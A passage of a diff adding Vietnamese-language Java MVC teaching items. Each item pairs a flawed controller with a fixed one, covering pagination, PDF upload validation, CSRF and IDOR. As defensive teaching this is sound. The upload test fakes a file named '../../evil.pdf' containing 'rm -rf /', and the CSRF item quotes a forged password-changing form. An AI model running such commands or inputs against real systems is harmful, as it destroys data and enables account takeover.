+                  ChannelRouter(OrderQueryService service) {
+                      this.webCtrl = new WebOrderController(service);
+                      this.apiCtrl = new ApiOrderRestController(service);
+                  }
+
+                  HttpResponse dispatch(String id, String acceptHeader) {
+                      if (acceptHeader != null && acceptHeader.contains("application/json")) {
+                          return apiCtrl.getOrderJson(id);
+                      }
+                      return webCtrl.viewOrderPage(id);
+                  }
+              }
+
+              public static void main(String[] args) {
+                  OrderQueryService sharedService = new OrderQueryService();
+
+                  HttpResponse brokenMobile = new LegacyController(sharedService).getOrder("ORD-42", "application/json");
+                  if (!"text/html".equals(brokenMobile.contentType())) {
+                      throw new AssertionError("Before should return wrong HTML content type");
+                  }
+
+                  ChannelRouter router = new ChannelRouter(sharedService);
+                  HttpResponse jsonResp = router.dispatch("ORD-42", "application/json");
+                  HttpResponse htmlResp = router.dispatch("ORD-42", "text/html");
+
+                  if (!"application/json".equals(jsonResp.contentType()) || !jsonResp.body().startsWith("{")) {
+                      throw new AssertionError("Mobile API did not receive JSON: " + jsonResp);
+                  }
+                  if (!"text/html".equals(htmlResp.contentType()) || !htmlResp.body().contains("<html>")) {
+                      throw new AssertionError("Web browser did not receive HTML: " + htmlResp);
+                  }
+                  System.out.println("After PASS: JSON=" + jsonResp.body() + " | HTML=" + htmlResp.body());
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcChannelNegotiationControllerDemo.java && java MvcChannelNegotiationControllerDemo
+            ```
+          - **Case biên tự thử:**
+            1. Thêm tình huống lỗi `OrderNotFoundException`: `WebOrderController` trả về view `"error/404"` (HTML) hoặc redirect, còn `ApiOrderRestController` trả về `404 application/json` với body `{"code":"ORDER_NOT_FOUND"}`.
+            2. Thử với header không hỗ trợ (như `Accept: application/xml`) để kiểm tra trả về `406 Not Acceptable` khi cấu hình chặt hợp đồng API.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Một hệ thống báo cáo phân trang danh sách 100.000 hóa đơn; controller tải toàn bộ dữ liệu vào Model rồi View mới cắt 20 dòng theo trang, khiến RAM tăng mạnh và thứ tự trang không ổn định. Nhóm cần đánh giá cách phân chia trách nhiệm lấy dữ liệu, phân trang và trình bày trong luồng MVC."
+        resolve: "Đẩy việc phân trang và sắp xếp xuống tầng truy xuất dữ liệu (Repository/SQL dùng Pageable, LIMIT/OFFSET hoặc keyset pagination kèm mệnh đề ORDER BY có trường khóa xác định duy nhất). Controller chỉ nhận tham số page, size, sort đã kiểm tra giới hạn hợp lệ rồi truyền xuống Service để nhận về đối tượng trang (chỉ gồm tối đa 20 bản ghi và siêu dữ liệu tổng số trang/phần tử) đưa vào Model cho View hiển thị thanh phân trang."
+        knowledge: "Phân trang tại tầng View hoặc bộ nhớ ứng dụng phá vỡ khả năng mở rộng vì ép hệ thống tải toàn bộ tập dữ liệu lớn qua mạng và RAM chỉ để hiển thị một phần nhỏ. Để phân trang nhất quán trong MVC, Model truyền cho View chỉ nên chứa lát cắt dữ liệu của trang hiện tại cùng siêu dữ liệu phân trang, còn sắp xếp xác định (deterministic ordering) ở tầng dữ liệu đảm bảo các trang không bị trùng hoặc sót dòng."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Controller nạp toàn bộ 100.000 bản ghi vào bộ nhớ rồi mới giao cho View cắt `20` dòng, vừa gây bùng nổ RAM/băng thông vừa thiếu `ORDER BY` tất định (khi nhiều hóa đơn cùng ngày tạo, DB trả thứ tự ngẫu nhiên giữa các trang gây trùng hoặc sót dòng).
+          - **Input gây sự cố:** Request `GET /invoices?page=2&size=20` tải hết `100_000` object vào `List`, thậm chí nếu client sửa `?size=999999` còn có nguy cơ `OutOfMemoryError`.
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.math.BigDecimal;
+          import java.util.*;
+
+          public class MvcDeterministicPaginationDemo {
+
+              record Invoice(long id, String createdDate, BigDecimal amount) {}
+              record PageRequest(int page, int size) {
+                  static final int MAX_PAGE_SIZE = 100;
+                  PageRequest {
+                      if (page < 0) page = 0;
+                      if (size <= 0) size = 20;
+                      if (size > MAX_PAGE_SIZE) size = MAX_PAGE_SIZE; // Chan DoS size qua lon
+                  }
+              }
+              record PageResult<T>(List<T> items, int page, int size, long totalElements) {
+                  int totalPages() { return (int) Math.ceil((double) totalElements / size); }
+              }
+
+              // ===== BEFORE: Tai toan bo 100.000 dong vao RAM roi moi cat o Controller/View =====
+              static List<Invoice> legacyLoadAllForView(List<Invoice> dbRows, int page, int size) {
+                  // Tai nguyen ca danh sach -> View moi subList (ton RAM va khong sort xac dinh)
+                  List<Invoice> loadedIntoModel = new ArrayList<>(dbRows);
+                  int from = Math.min(page * size, loadedIntoModel.size());
+                  int to = Math.min(from + size, loadedIntoModel.size());
+                  return loadedIntoModel.subList(from, to);
+              }
+
+              // ===== AFTER: Repository chi doc lat cat 20 dong + ORDER BY tie-breaker theo id =====
+              static class InvoiceRepository {
+                  private final List<Invoice> storage;
+                  InvoiceRepository(List<Invoice> storage) { this.storage = storage; }
+
+                  PageResult<Invoice> findPageDeterministic(PageRequest req) {
+                      List<Invoice> sortedSlice = storage.stream()
+                              // Sort theo createdDate DESC, tie-breaker id DESC de khong bao gio trung/sot trang
+                              .sorted(Comparator.comparing(Invoice::createdDate).reversed()
+                                      .thenComparing(Comparator.comparingLong(Invoice::id).reversed()))
+                              .skip((long) req.page() * req.size())
+                              .limit(req.size())
+                              .toList();
+                      return new PageResult<>(sortedSlice, req.page(), req.size(), storage.size());
+                  }
+              }
+
+              public static void main(String[] args) {
+                  List<Invoice> table = new ArrayList<>(10_000);
+                  for (long i = 1; i <= 10_000; i++) {
+                      // Nhieu hoa don co cung ngay tao -> thieu tie-breaker se mat on dinh
+                      table.add(new Invoice(i, "2026-11-29", BigDecimal.valueOf(100)));
+                  }
+                  InvoiceRepository repo = new InvoiceRepository(table);
+
+                  // Controller kiem soat size max=100 du client gui size=50000
+                  PageRequest safeReq = new PageRequest(0, 20);
+                  PageResult<Invoice> page0 = repo.findPageDeterministic(safeReq);
+                  PageResult<Invoice> page1 = repo.findPageDeterministic(new PageRequest(1, 20));
+
+                  if (page0.items().size() != 20 || page0.totalPages() != 500) {
+                      throw new AssertionError("Unexpected page size/total: " + page0.items().size());
+                  }
+                  // Xac nhan trang 0 (id 10000..9981) va trang 1 (id 9980..9961) noi tiep khong trung khong sot
+                  if (page0.items().getLast().id() != 9981 || page1.items().getFirst().id() != 9980) {
+                      throw new AssertionError("Pagination tie-breaker order unstable!");
+                  }
+                  PageRequest clamped = new PageRequest(0, 99999);
+                  if (clamped.size() != 100) {
+                      throw new AssertionError("Size limit clamping failed!");
+                  }
+                  System.out.println("After PASS: Model only holds 20 items, deterministic order id="
+                          + page0.items().getFirst().id() + ".." + page1.items().getLast().id());
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcDeterministicPaginationDemo.java && java MvcDeterministicPaginationDemo
+            ```
+          - **Case biên tự thử:**
+            1. Truyền `page = 9999` (vượt quá tổng số trang) để xác minh trả về danh sách rỗng `items().isEmpty()` mà không ném `IndexOutOfBoundsException`.
+            2. Truyền `size = 999999` và `page = -5` để xác minh Controller chuẩn hóa về ngưỡng an toàn trước khi gọi Service/Repository.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Một trang tạo hợp đồng cho phép đính kèm file PDF; controller chỉ dựa vào đuôi tệp mà View hiển thị, nên request tùy chỉnh có thể gửi tệp sai định dạng và tạo bản ghi không đọc được. Người học cần xác định ranh giới tin cậy của dữ liệu request, yêu cầu validation và cách phản hồi lỗi qua View."
+        resolve: "Không tin cậy tên tệp, đuôi tệp hay header Content-Type do client gửi lên. Tại tầng tiếp nhận hoặc Service trước khi lưu, phải kiểm tra dung lượng tối đa, đọc chữ ký byte đầu (magic bytes %PDF-) và xác thực cấu trúc tệp PDF bằng thư viện phân tích hợp lệ, đồng thời đổi tên tệp lưu trữ bằng mã sinh ngẫu nhiên. Nếu không đạt, trả lại View kèm thông báo lỗi cụ thể ở trường đính kèm và giữ nguyên thông tin hợp đồng đã nhập."
+        knowledge: "Mọi siêu dữ liệu tệp tải lên từ HTTP request (tên tệp, phần mở rộng, MIME type) đều thuộc vùng không tin cậy (untrusted input) và có thể bị giả mạo dễ dàng. Ranh giới tin cậy (trust boundary) nằm tại phía server, đòi hỏi xác thực nội dung thực tế của tệp trước khi thay đổi trạng thái Model và phản hồi lỗi thân thiện trở lại View."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Controller chỉ kiểm tra `filename.endsWith(".pdf")` hoặc `Content-Type: application/pdf` (đều là metadata do client gửi lên qua HTTP request, nằm ngoài trust boundary), không kiểm tra magic bytes cũng như nội dung thật của tệp.
+          - **Input giả mạo:** Client đổi tên file script hoặc văn bản `shell.sh` thành `contract.pdf` rồi upload -> Controller cho qua, lưu hợp đồng trỏ tới file rác không mở được (hoặc nguy cơ path traversal nếu giữ nguyên `../contract.pdf` làm tên file lưu trữ).
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.nio.charset.StandardCharsets;
+          import java.util.*;
+
+          public class MvcTrustedPdfUploadValidationDemo {
+
+              record UploadedFile(String originalFilename, String contentType, byte[] bytes) {}
+              record ContractFormResult(String viewName, Map<String, String> fieldErrors, String storedObjectKey) {}
+
+              // ===== BEFORE: Tin tuong duoi file va Content-Type tu client =====
+              static ContractFormResult unsafeUpload(UploadedFile file) {
+                  if (file.originalFilename().toLowerCase().endsWith(".pdf")
+                          && "application/pdf".equalsIgnoreCase(file.contentType())) {
+                      return new ContractFormResult("redirect:/contracts/ok", Map.of(), file.originalFilename());
+                  }
+                  return new ContractFormResult("contract/form", Map.of("attachment", "Invalid extension"), null);
+              }
+
+              // ===== AFTER: Xac thuc Magic Bytes + Size + cau truc co ban o Server + Sinh UUID storage key =====
+              static final int MAX_PDF_BYTES = 5 * 1024 * 1024;
+              static final byte[] PDF_MAGIC = "%PDF-".getBytes(StandardCharsets.US_ASCII);
+
+              static ContractFormResult safeUpload(UploadedFile file) {
+                  Map<String, String> errors = new LinkedHashMap<>();
+                  byte[] data = (file == null || file.bytes() == null) ? new byte[0] : file.bytes();
+
+                  if (data.length == 0 || data.length > MAX_PDF_BYTES) {
+                      errors.put("attachment", "File phai co kich thuoc tu 1 byte den 5MB");
+                  } else if (!startsWith(data, PDF_MAGIC) || !containsPdfTrailer(data)) {
+                      errors.put("attachment", "Noi dung tep khong phai dinh dang PDF hop le");
+                  }
+
+                  if (!errors.isEmpty()) {
+                      // Tra lai view bieu mau cung loi truong attachment (giu nguyen form du lieu khac)
+                      return new ContractFormResult("contract/form", errors, null);
+                  }
+                  // Khong dung originalFilename de tranh Path Traversal (../)
+                  String safeStorageKey = "contracts/" + UUID.randomUUID() + ".pdf";
+                  return new ContractFormResult("redirect:/contracts/ok", Map.of(), safeStorageKey);
+              }
+
+              private static boolean startsWith(byte[] data, byte[] prefix) {
+                  if (data.length < prefix.length) return false;
+                  for (int i = 0; i < prefix.length; i++) {
+                      if (data[i] != prefix[i]) return false;
+                  }
+                  return true;
+              }
+
+              private static boolean containsPdfTrailer(byte[] data) {
+                  String text = new String(data, StandardCharsets.US_ASCII);
+                  return text.contains("%%EOF");
+              }
+
+              public static void main(String[] args) {
+                  UploadedFile disguisedExecutable = new UploadedFile(
+                          "../../evil.pdf",
+                          "application/pdf",
+                          "#!/bin/bash\nrm -rf /".getBytes(StandardCharsets.UTF_8)
+                  );
+                  UploadedFile validPdf = new UploadedFile(
+                          "hop-dong.pdf",
+                          "application/pdf",
+                          "%PDF-1.7\n1 0 obj\n<<>>\nendobj\n%%EOF".getBytes(StandardCharsets.US_ASCII)
+                  );
+
+                  ContractFormResult beforeBad = unsafeUpload(disguisedExecutable);
+                  if (!"redirect:/contracts/ok".equals(beforeBad.viewName())) {
+                      throw new AssertionError("Before should have falsely accepted fake PDF");
+                  }
+
+                  ContractFormResult afterRejected = safeUpload(disguisedExecutable);
+                  if (!"contract/form".equals(afterRejected.viewName())
+                          || !afterRejected.fieldErrors().containsKey("attachment")) {
+                      throw new AssertionError("Fake PDF must be rejected back to form view: " + afterRejected);
+                  }
+
+                  ContractFormResult afterAccepted = safeUpload(validPdf);
+                  if (afterAccepted.storedObjectKey() == null
+                          || afterAccepted.storedObjectKey().contains("..")) {
+                      throw new AssertionError("Valid PDF failed or unsafe path generated: " + afterAccepted);
+                  }
+                  System.out.println("Fake PDF rejected -> " + afterRejected.fieldErrors()
+                          + " | Valid PDF stored as -> " + afterAccepted.storedObjectKey());
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcTrustedPdfUploadValidationDemo.java && java MvcTrustedPdfUploadValidationDemo
+            ```
+          - **Case biên tự thử:**
+            1. Truyền file chỉ có 5 byte đầu `%PDF-` nhưng thiếu phần thân/trailer `%%EOF` để kiểm chứng bước kiểm tra cấu trúc tối thiểu từ chối tệp cụt.
+            2. Trong môi trường production, thay `containsPdfTrailer` bằng trình parse thật (như Apache PDFBox `Loader.loadPDF`) để phát hiện file PDF hỏng hoặc chứa JavaScript nhúng.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Một chức năng đổi mật khẩu gửi POST từ form đã đăng nhập; người dùng truy cập trang ngoài vẫn có thể khiến trình duyệt gửi request kèm cookie phiên, trong khi kiểm thử chỉ xác nhận submit từ View chính thức. Nhóm cần đánh giá cơ chế bảo vệ tương tác thay đổi trạng thái và giới hạn của kiểm tra ở phía giao diện."
+        resolve: "Bật cơ chế chống CSRF bằng Synchronizer Token Pattern (sinh CSRF token ngẫu nhiên gắn vào phiên và nhúng làm trường ẩn trong form View, Controller/Filter đối chiếu token khi nhận POST), kết hợp đặt thuộc tính SameSite=Lax hoặc Strict cho cookie phiên và yêu cầu nhập lại mật khẩu hiện tại cho thao tác nhạy cảm. Đồng thời bổ sung kiểm thử tích hợp gửi request POST thiếu hoặc sai CSRF token để xác minh server từ chối bằng HTTP 403."
+        knowledge: "Trình duyệt tự động đính kèm cookie phiên vào các request cross-site, nên việc xác thực cookie hay kiểm tra từ giao diện người dùng không ngăn được tấn công Cross-Site Request Forgery (CSRF). Các thao tác thay đổi trạng thái trong MVC bắt buộc phải có bằng chứng chủ đích từ nguồn phát sinh hợp lệ của ứng dụng (CSRF token) được xác minh ở phía server."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Endpoint `POST /account/password` chỉ kiểm tra `sessionCookie` (vốn tự động được trình duyệt đính kèm khi một trang web độc hại gửi form ẩn `action="https://app.example/account/password"`), không kiểm tra **Synchronizer CSRF Token** và cũng không yêu cầu xác nhận mật khẩu hiện tại.
+          - **Kịch bản lỗi:** Nạn nhân đang đăng nhập mở tab chứa `<form method="POST" action=".../password"><input name="newPassword" value="hacked123"/></form>` tự submit -> trình duyệt tự gắn `JSESSIONID` hợp lệ và mật khẩu bị đổi trái phép.
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.security.MessageDigest;
+          import java.security.SecureRandom;
+          import java.util.*;
+
+          public class MvcCsrfSynchronizerTokenDemo {
+
+              record Session(String sessionId, String userId, String csrfToken, String passwordHash) {}
+              record HttpRequest(String sessionId, String submittedCsrf, String currentPwd, String newPwd) {}
+              record HttpResponse(int status, String body) {}
+
+              // ===== BEFORE: Chi kiem tra cookie session -> bi CSRF tan cong tu trang ngoai =====
+              static HttpResponse unsafeChangePassword(Map<String, Session> sessions, HttpRequest req) {
+                  Session s = sessions.get(req.sessionId());
+                  if (s == null) return new HttpResponse(401, "Unauthorized");
+                  sessions.put(s.sessionId(), new Session(s.sessionId(), s.userId(), s.csrfToken(), "HASH:" + req.newPwd()));
+                  return new HttpResponse(200, "Password changed");
+              }
+
+              // ===== AFTER: Xac minh CSRF token (constant-time) + Re-auth mat khau cu =====
+              static HttpResponse safeChangePassword(Map<String, Session> sessions, HttpRequest req) {
+                  Session s = sessions.get(req.sessionId());
+                  if (s == null) return new HttpResponse(401, "Unauthorized");
+
+                  if (req.submittedCsrf() == null || !MessageDigest.isEqual(
+                          s.csrfToken().getBytes(), req.submittedCsrf().getBytes())) {
+                      return new HttpResponse(403, "Forbidden: Invalid or missing CSRF token");
+                  }
+                  if (!("HASH:" + req.currentPwd()).equals(s.passwordHash())) {
+                      return new HttpResponse(400, "Current password mismatch");
+                  }
+                  sessions.put(s.sessionId(), new Session(s.sessionId(), s.userId(), s.csrfToken(), "HASH:" + req.newPwd()));
+                  return new HttpResponse(200, "Password changed safely");
+              }
+
+              private static String generateToken() {
+                  byte[] bytes = new byte[24];
+                  new SecureRandom().nextBytes(bytes);
+                  return Base64.getUrlEncoder().withoutPadding().encodeToString(bytes);
+              }
+
+              public static void main(String[] args) {
+                  String csrf = generateToken();
+                  Map<String, Session> sessionStore = new HashMap<>();
+                  sessionStore.put("SID-1", new Session("SID-1", "alice", csrf, "HASH:oldPass"));
+
+                  // Cross-site request tu trang doc hai: co cookie SID-1 nhung thieu CSRF token
+                  HttpRequest forgedCrossSite = new HttpRequest("SID-1", null, null, "hacked123");
+
+                  // Test Before: bi doi mat khau thanh cong!
+                  Map<String, Session> vulnStore = new HashMap<>(sessionStore);
+                  HttpResponse beforeRes = unsafeChangePassword(vulnStore, forgedCrossSite);
+                  if (beforeRes.status() != 200 || !"HASH:hacked123".equals(vulnStore.get("SID-1").passwordHash())) {
+                      throw new AssertionError("Before should demonstrate CSRF vulnerability");
+                  }
+
+                  // Test After: tu choi bang 403 va mat khau van giu nguyen
+                  HttpResponse blocked = safeChangePassword(sessionStore, forgedCrossSite);
+                  if (blocked.status() != 403 || !"HASH:oldPass".equals(sessionStore.get("SID-1").passwordHash())) {
+                      throw new AssertionError("CSRF attack was not blocked with 403: " + blocked);
+                  }
+
+                  // Test form chinh thuc kem CSRF token dung + mat khau hien tai dung
+                  HttpRequest legitimate = new HttpRequest("SID-1", csrf, "oldPass", "newStrongPass!");
+                  HttpResponse ok = safeChangePassword(sessionStore, legitimate);
+                  if (ok.status() != 200 || !"HASH:newStrongPass!".equals(sessionStore.get("SID-1").passwordHash())) {
+                      throw new AssertionError("Legitimate request failed: " + ok);
+                  }
+                  System.out.println("CSRF blocked=" + blocked.status() + " | Legitimate submit=" + ok.status());
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcCsrfSynchronizerTokenDemo.java && java MvcCsrfSynchronizerTokenDemo
+            ```
+          - **Case biên tự thử:**
+            1. Gửi `submittedCsrf = "forged-token"` (sai token thay vì `null`) để kiểm tra đều bị chặn bằng `403`.
+            2. Gửi `csrf` đúng nhưng `currentPwd` sai để xác nhận lớp bảo vệ thứ hai chặn kẻ lợi dụng phiên đang mở máy.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        situation: "Một hệ thống quản lý lương có trang chi tiết nhân viên; controller chỉ kiểm tra người dùng đăng nhập, nhưng ai cũng có thể đổi mã nhân viên trên URL để xem phiếu lương người khác. Đội phát triển cần phân tích quyền truy cập theo tài nguyên và vị trí kiểm tra trong luồng Controller đến Model."
+        resolve: "Bổ sung kiểm tra phân quyền mức đối tượng/tài nguyên (object-level authorization) dựa trên danh tính người dùng hiện tại lấy từ ngữ cảnh xác thực phía server (như SecurityContext), tuyệt đối không chỉ dựa vào tham số trên URL. Thực hiện kiểm tra quyền sở hữu hoặc vai trò quản lý trực tiếp ngay tại điểm vào nghiệp vụ (Service hoặc lớp bảo vệ trước khi truy vấn/trả phiếu lương), và trả về 403/404 nếu không hợp lệ."
+        knowledge: "Lỗ hổng Broken Object Level Authorization (IDOR) xảy ra khi hệ thống chỉ kiểm tra xác thực (Authentication - đã đăng nhập) mà bỏ qua ủy quyền (Authorization - có quyền trên bản ghi cụ thể hay không). Trong luồng Controller–Model, phân quyền theo tài nguyên phải gắn chặt với nghiệp vụ hoặc lớp bảo vệ dữ liệu để đảm bảo mọi kênh gọi tới Model đều bị chặn nếu vi phạm quyền truy cập."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Controller chỉ kiểm tra **Authentication** (đã đăng nhập hay chưa), hoàn toàn bỏ qua **Object-Level Authorization (IDOR)** khi truy vấn theo `employeeId` lấy từ path URL. Hơn nữa việc kiểm tra quyền cũng không nằm tại cổng nghiệp vụ của Model/Service nên bất kỳ kênh gọi nào đều truy xuất tự do.
+          - **Input khai thác:** Nhân viên `emp-101` (đã login hợp lệ) sửa URL từ `/payroll/emp-101` thành `/payroll/emp-102` -> xem được toàn bộ mức lương của đồng nghiệp `emp-102`.
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.math.BigDecimal;
+          import java.util.*;
+
+          public class MvcObjectLevelAuthorizationDemo {
+
+              enum Role { EMPLOYEE, HR_MANAGER }
+              record AuthenticatedUser(String userId, Role role) {}
+              record Payslip(String employeeId, String fullName, BigDecimal netSalary) {}
+
+              static class AccessDeniedException extends RuntimeException {
+                  AccessDeniedException(String msg) { super(msg); }
+              }
+
+              // ===== BEFORE: Chi check da login, ai cung doc duoc bang ID tren URL =====
+              static class UnsafePayrollController {
+                  private final Map<String, Payslip> db;
+                  UnsafePayrollController(Map<String, Payslip> db) { this.db = db; }
+
+                  Payslip getPayslip(AuthenticatedUser actor, String targetEmployeeId) {
+                      if (actor == null) throw new SecurityException("Not logged in");
+                      return db.get(targetEmployeeId); // IDOR: khong kiem tra actor co quyen xem targetEmployeeId!
+                  }
+              }
+
+              // ===== AFTER: Phan quyen muc tai nguyen dat ngay trong Service/Model truoc khi tra du lieu =====
+              static class PayrollService {
+                  private final Map<String, Payslip> db;
+                  PayrollService(Map<String, Payslip> db) { this.db = db; }
+
+                  Payslip viewPayslip(AuthenticatedUser actor, String targetEmployeeId) {
+                      if (actor == null) throw new AccessDeniedException("Unauthenticated");
+                      boolean isOwner = actor.userId().equals(targetEmployeeId);
+                      boolean isHrManager = actor.role() == Role.HR_MANAGER;
+                      if (!isOwner && !isHrManager) {
+                          throw new AccessDeniedException("User " + actor.userId()
+                                  + " cannot access payslip of " + targetEmployeeId);
+                      }
+                      Payslip payslip = db.get(targetEmployeeId);
+                      if (payslip == null) throw new NoSuchElementException("Payslip not found");
+                      return payslip;
+                  }
+              }
+
+              static class SafePayrollController {
+                  private final PayrollService service;
+                  SafePayrollController(PayrollService service) { this.service = service; }
+
+                  String getPayslipView(AuthenticatedUser authenticatedActor, String urlEmployeeId) {
+                      try {
+                          Payslip p = service.viewPayslip(authenticatedActor, urlEmployeeId);
+                          return "200:view/payslip|" + p.employeeId() + "=" + p.netSalary();
+                      } catch (AccessDeniedException ex) {
+                          return "403:error/forbidden";
+                      } catch (NoSuchElementException ex) {
+                          return "404:error/not-found";
+                      }
+                  }
+              }
+
+              public static void main(String[] args) {
+                  Map<String, Payslip> db = Map.of(
+                          "emp-101", new Payslip("emp-101", "Alice", new BigDecimal("2000")),
+                          "emp-102", new Payslip("emp-102", "Bob", new BigDecimal("4500"))
+                  );
+                  AuthenticatedUser alice = new AuthenticatedUser("emp-101", Role.EMPLOYEE);
+                  AuthenticatedUser hr = new AuthenticatedUser("hr-01", Role.HR_MANAGER);
+
+                  // Before: Alice doc trom duoc phieu luong cua Bob
+                  Payslip leaked = new UnsafePayrollController(db).getPayslip(alice, "emp-102");
+                  if (!"emp-102".equals(leaked.employeeId())) {
+                      throw new AssertionError("Before should demonstrate IDOR leak");
+                  }
+
+                  // After: Alice bi chan 403 khi xem emp-102, nhung xem duoc emp-101; HR xem duoc emp-102
+                  SafePayrollController safeCtrl = new SafePayrollController(new PayrollService(db));
+                  String idorAttempt = safeCtrl.getPayslipView(alice, "emp-102");
+                  String selfView = safeCtrl.getPayslipView(alice, "emp-101");
+                  String hrView = safeCtrl.getPayslipView(hr, "emp-102");
+
+                  if (!idorAttempt.startsWith("403:") || !selfView.startsWith("200:") || !hrView.startsWith("200:")) {
+                      throw new AssertionError("Object-level auth failed: " + idorAttempt + " | " + selfView);
+                  }
+                  System.out.println("IDOR attempt=" + idorAttempt + " | Self=" + selfView + " | HR=" + hrView);
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcObjectLevelAuthorizationDemo.java && java MvcObjectLevelAuthorizationDemo
+            ```
+          - **Case biên tự thử:**
+            1. Thử trường hợp `alice` gửi yêu cầu tới một `employeeId` không tồn tại (`emp-999`): đảm bảo trả về `403` (kiểm tra quyền trước hoặc dùng chung lỗi không tồn tại hợp lý) để tránh attacker dò tìm ID nhân viên đang tồn tại trong hệ thống.
+            2. Chuyển kiểm thử trực tiếp trên `PayrollService` (không qua Controller) để xác nhận nếu một API controller khác gọi nhầm vẫn được bảo vệ bởi lớp nghiệp vụ.
+        readmeRelated:
+          anchorList: []
+      - index: 5
+        situation: "Một ứng dụng đặt vé thêm thông báo thành công vào Model rồi trả redirect sau khi lưu; trình duyệt đến trang mới nhưng thông báo biến mất vì dữ liệu request trước không còn. Người học cần xác định vòng đời dữ liệu Model qua redirect và cách hỗ trợ thông báo một lần."
+        resolve: "Sử dụng cơ chế Flash Attributes (như RedirectAttributes.addFlashAttribute(...) trong Spring MVC) thay vì Model.addAttribute(...) thông thường trước khi trả về redirect. Dữ liệu thông báo được lưu tạm thời trong phiên ở request POST và tự động đưa vào Model của request GET kế tiếp sau redirect, rồi bị xóa ngay sau khi render để tránh hiện lại khi người dùng tải lại trang."
+        knowledge: "Lệnh HTTP redirect kết thúc chu trình request/response hiện tại và buộc trình duyệt phát sinh một request GET hoàn toàn mới, khiến mọi thuộc tính trong Model gắn với vòng đời request bị hủy. Flash scope là cơ chế cầu nối vòng đời ngắn hạn giữa hai request liên tiếp trong mô hình Post/Redirect/Get để truyền thông báo phản hồi một lần."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Request `POST /bookings` ghi `model.put("successMessage", "Dat ve thanh cong")` vào **Request-scoped Model** rồi trả về `302/303 Redirect` tới `GET /bookings/T-01`. Vì HTTP Redirect bắt trình duyệt tạo một request `GET` hoàn toàn mới, mọi dữ liệu trong Model của request `POST` cũ đã bị hủy.
+          - **Hậu quả thực tế:** Trang đích `/bookings/T-01` render bình thường nhưng banner thông báo thành công biến mất hoàn toàn (`null`). Ngược lại, nếu giữ vĩnh viễn trong Session thường thì mỗi lần F5 banner lại hiện mãi không tắt.
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.util.*;
+
+          public class MvcFlashAttributesRedirectDemo {
+
+              record HttpResponse(int status, String redirectLocation, Map<String, Object> renderedModel) {}
+
+              // ===== BEFORE: Dung Request Model cho Redirect -> mat du lieu o GET ke tiep =====
+              static class LegacyBookingController {
+                  HttpResponse postBookTicket() {
+                      Map<String, Object> requestModel = new HashMap<>();
+                      requestModel.put("flashSuccess", "Dat ve thanh cong"); // Mat ngay khi tra 303!
+                      return new HttpResponse(303, "/bookings/101", null);
+                  }
+
+                  HttpResponse getBookingDetail(String id) {
+                      Map<String, Object> freshGetModel = new HashMap<>();
+                      return new HttpResponse(200, null, freshGetModel); // Khong co flashSuccess
+                  }
+              }
+
+              // ===== AFTER: FlashMap song tam qua 1 redirect va tu xoa ngay sau GET dau tien =====
+              static class FlashScopeStore {
+                  private final Map<String, Map<String, Object>> sessionFlash = new HashMap<>();
+
+                  void putFlash(String sessionId, String key, Object val) {
+                      sessionFlash.computeIfAbsent(sessionId, k -> new HashMap<>()).put(key, val);
+                  }
+
+                  Map<String, Object> consumeFlash(String sessionId) {
+                      Map<String, Object> attrs = sessionFlash.remove(sessionId); // Doc xong xoa ngay (one-time)
+                      return attrs == null ? Map.of() : attrs;
+                  }
+              }
+
+              static class CleanBookingController {
+                  private final FlashScopeStore flashStore;
+                  CleanBookingController(FlashScopeStore flashStore) { this.flashStore = flashStore; }
+
+                  HttpResponse postBookTicket(String sessionId) {
+                      flashStore.putFlash(sessionId, "successMessage", "Dat ve #101 thanh cong!");
+                      return new HttpResponse(303, "/bookings/101", null);
+                  }
+
+                  HttpResponse getBookingDetail(String sessionId, String id) {
+                      Map<String, Object> model = new HashMap<>(flashStore.consumeFlash(sessionId));
+                      model.put("ticketId", id);
+                      return new HttpResponse(200, null, model);
+                  }
+              }
+
+              public static void main(String[] args) {
+                  // Before: GET sau redirect mat thong bao
+                  LegacyBookingController before = new LegacyBookingController();
+                  before.postBookTicket();
+                  HttpResponse beforeGet = before.getBookingDetail("101");
+                  if (beforeGet.renderedModel().containsKey("flashSuccess")) {
+                      throw new AssertionError("Before should lose request model across redirect");
+                  }
+
+                  // After: GET lan 1 nhan duoc thong bao; F5 (GET lan 2) khong bi lap lai thong bao cu
+                  CleanBookingController after = new CleanBookingController(new FlashScopeStore());
+                  HttpResponse postRes = after.postBookTicket("SESS-A");
+                  if (postRes.status() != 303) throw new AssertionError("Expected 303");
+
+                  HttpResponse firstGet = after.getBookingDetail("SESS-A", "101");
+                  HttpResponse f5SecondGet = after.getBookingDetail("SESS-A", "101");
+
+                  if (!"Dat ve #101 thanh cong!".equals(firstGet.renderedModel().get("successMessage"))) {
+                      throw new AssertionError("Flash attribute missing on first GET after redirect!");
+                  }
+                  if (f5SecondGet.renderedModel().containsKey("successMessage")) {
